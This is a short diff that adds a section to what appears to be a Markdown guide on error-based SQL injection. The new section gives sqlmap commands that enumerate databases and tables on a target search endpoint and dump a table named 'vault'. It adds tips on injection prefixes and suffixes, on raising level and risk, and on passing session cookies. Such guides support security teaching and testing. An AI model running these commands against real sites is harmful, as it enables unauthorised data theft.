@@ -107,6 +107,17 @@ No function that echoes data in an error → use [UNION](union-based.md) or
 
 ---
 
+## With sqlmap (standard tool)
+`--technique=E` = error-based only. sqlmap pages around the ~32-char `updatexml` limit by itself.
+```bash
+sqlmap -u "$T/search?q=a" -p q --technique=E --batch --dbs
+sqlmap -u "$T/search?q=a" -p q --technique=E --batch -D appdb --tables
+sqlmap -u "$T/search?q=a" -p q --technique=E --batch -D appdb -T vault --dump
+```
+- Not found? Help it with the frame from the table above: `--prefix "%' AND " --suffix "-- -"`,
+  or raise `--level 3 --risk 2`. Logged in: `--cookie "session=<cookie>"`. POST: `--data "q=a"`.
+- More: [tools/sqlmap.md](../tools/sqlmap.md).
+
 ## Script
 
 Does steps 4–5 (paging) for you; use it for any `X`:
